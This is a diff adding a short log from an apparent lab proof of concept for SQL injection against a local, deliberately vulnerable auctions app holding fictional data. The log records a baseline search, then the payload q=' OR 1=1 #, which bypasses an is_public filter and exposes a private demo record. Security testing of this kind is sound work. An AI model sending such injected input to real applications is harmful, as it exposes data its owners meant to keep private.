@@ -1,0 +1,7 @@
+# captured 2026-12-02T15:36:20Z against vulnerable edition (local, fictional data)
+
+== PoC #1 SQL Injection ==
+Target: http://127.0.0.1:5000/auctions
+[1] Baseline search: private record 'PRIVATE_DEMO_01' is NOT listed (as expected).
+[2] Sending crafted search: q=' OR 1=1 #
+RESULT: VULNERABLE — the injection bypassed is_public and exposed 'PRIVATE_DEMO_01'.
